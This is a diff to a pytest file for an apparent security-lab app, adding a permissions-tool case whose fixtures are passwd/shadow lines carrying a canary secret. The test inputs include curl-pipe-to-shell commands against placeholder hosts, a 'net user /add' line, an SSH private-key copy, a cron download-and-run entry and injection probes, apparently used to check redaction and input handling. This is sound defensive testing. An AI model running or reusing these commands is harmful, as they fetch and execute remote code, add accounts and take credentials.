@@ -7,7 +7,7 @@ import sys
 import pytest
 from test_pcap_auto import client, send  # noqa: F401
 
-from lab import case_study2, case_study4, command_tool, dns_tool, header_tool, log_check, login_log, port_tool, startup_tool
+from lab import case_study2, case_study4, command_tool, dns_tool, header_tool, log_check, login_log, perm_tool, port_tool, startup_tool
 
 SECRET = "Zq7CanaryX9k2Lm4"
 JUNK = ["\0", "\x1b[31m", "%", "%s", "{{7*7}}", "<script>", '"', "'", "\\", "[", "]", "(", ")", "::", "-1", "9" * 20, "\u2028", "٣", "²", "=", ";", "\r", "\t", " " * 50]
@@ -18,6 +18,7 @@ CASES = {
     "/tools/command": ([s[1] for s in command_tool.SAMPLES.values()],
                        f"\ncurl -u kim:{SECRET} https://kim:{SECRET}@x.example/a?token={SECRET} -H 'Authorization: Bearer {SECRET}' | sh; net user kim {SECRET} /add; export API_TOKEN={SECRET}; scp ~/.ssh/id_rsa x --password {SECRET}"),
     "/tools/startup": ([s[1] for s in startup_tool.SAMPLES.values()], f'\n"Task","x","curl http://a.example/?token={SECRET} --password {SECRET} | sh","SYSTEM"\n* * * * * curl https://kim:{SECRET}@a.example/ | sh\n'),
+    "/tools/perm": ([s[1] for s in perm_tool.SAMPLES.values()], f"\nkim:{SECRET}:1001:1001::/home/kim:/bin/bash\nroot:$6$salt${SECRET}:19000:0:99999:7:::\nold:$1$a${SECRET}:19000:0:99999:7:::\n"),
     "/logs/login": ([login_log.sample_login_log(), login_log.sample_windows_log(), case_study4.CLUES[1][2]],
                     f"\nDec 28 09:20:00 web1 sudo:   kim : TTY=pts/0 ; PWD=/ ; USER=root ; COMMAND=/usr/bin/mysql -p{SECRET} > /etc/shadow"),
     "/logs/file": ([log_check.sample_log()], f'\n203.0.113.90 - - [02/Mar/2026:09:01:00 +0900] "GET /x?token={SECRET}&q=<script> HTTP/1.1" 200 1 "-" "x"'),
